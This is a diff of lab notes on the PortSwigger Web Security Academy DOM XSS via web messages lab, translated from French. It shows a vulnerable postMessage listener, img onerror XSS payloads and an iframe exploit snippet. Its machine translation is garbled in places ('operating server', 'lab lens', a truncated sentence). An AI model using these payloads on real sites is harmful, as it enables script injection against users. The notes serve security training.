@@ -1,18 +1,37 @@
 ---
-icon: code
+description: >-
+  XSS DOM via Web Messages notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
+icon: code-branch
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
-
 # XSS DOM via Web Messages
 
-### DOM XSS using web messages
+### DOM XSS Using Web Messages
 
 {% embed url="https://portswigger.net/web-security/dom-based/controlling-the-web-message-source/lab-dom-xss-using-web-messages" %}
 
-Exploiter une vulnérabilité de type DOM XSS basée sur les messages web (`postMessage`) pour provoquer l’appel de la fonction `print()` sur la page cible en envoyant une charge via le serveur d’exploit.
+Exploit an XSS-based DOM vulnerability based on web messages (`postMessage`) to cause the `print()` function to be called on the target page by sending a load via the operating server.
 
-#### Comportement observé (code source)
+#### Observed Behaviour (source Code)
 
-La page écoute les messages postés et injecte directement le contenu reçu dans l’élément `#ads` sans désinfection :
+The page listens to posted messages and directly injects received content into `#ads` element without disinfection:
 
 <pre class="language-html"><code class="lang-html"><strong>&#x3C;script>
 </strong>   window.addEventListener('message', function(e) {
@@ -21,18 +40,18 @@ La page écoute les messages postés et injecte directement le contenu reçu dan
 &#x3C;/script>
 </code></pre>
 
-Cela signifie que tout `e.data` reçu sera rendu comme HTML dans `#ads`, ouvrant la porte à une XSS DOM si un attaquant peut poster un message contrôlé.
+This means that any `e.data` received will be rendered as HTML in `#ads`, opening the door to an XSS DOM if an attacker can post a controlled message.
 
 <figure><img src="../../.gitbook/assets/image (3070).png" alt=""><figcaption></figcaption></figure>
 
-#### Tests interactifs (console)
+#### Tests Interactifs (console)
 
-Exemples de messages envoyés depuis la console du parent / d’un iframe pour vérifier le comportement :
+Examples of messages sent from the parent's console / d
 
 * message texte simple
 
 ```javascript
-window.parent.postMessage('This is a test'); 
+window.parent.postMessage('This is a test');
 ```
 
 <figure><img src="../../.gitbook/assets/image (3071).png" alt=""><figcaption></figcaption></figure>
@@ -40,7 +59,7 @@ window.parent.postMessage('This is a test');
 * injection HTML
 
 ```javascript
-window.parent.postMessage('<h1>hello</h1>'); 
+window.parent.postMessage('<h1>hello</h1>');
 ```
 
 <figure><img src="../../.gitbook/assets/image (3072).png" alt="" width="490"><figcaption></figcaption></figure>
@@ -48,22 +67,22 @@ window.parent.postMessage('<h1>hello</h1>');
 * test d’alerte (XSS)
 
 ```jsx
-window.parent.postMessage("<img src='0' onerror=alert(0)>"); 
+window.parent.postMessage("<img src='0' onerror=alert(0)>");
 ```
 
 <figure><img src="../../.gitbook/assets/image (3073).png" alt=""><figcaption></figcaption></figure>
 
-* provoquer `print()` (objectif du labo)
+* cause `print()` ( lab lens)
 
 ```javascript
-window.parent.postMessage("<img src='0' onerror=print()>"); 
+window.parent.postMessage("<img src='0' onerror=print()>");
 ```
 
 <figure><img src="../../.gitbook/assets/image (3074).png" alt=""><figcaption></figcaption></figure>
 
-#### Exploit par iframe (serveur d’exploit)
+#### Exploit Par Iframe (serveur D’exploit)
 
-Exemple d’HTML hébergé sur votre serveur d’exploit qui charge la page cible dans un iframe puis poste la charge utile au chargement de l’iframe :
+Example of the HTML hosted on your server that loads the target page into an iframe and then posts the payload to the load of the iframe:
 
 ```mathml
 <iframe
@@ -76,7 +95,7 @@ Exemple d’HTML hébergé sur votre serveur d’exploit qui charge la page cibl
 
 <figure><img src="../../.gitbook/assets/image (3075).png" alt=""><figcaption></figcaption></figure>
 
-Pour déclencher `print()` sur la page cible, envoyer la charge utile contenant l’élément `img` avec `onerror=print()` :
+To trigger `print()` on the target page, send the payload containing `img` element with `onerror=print()`:
 
 ```html
 <iframe
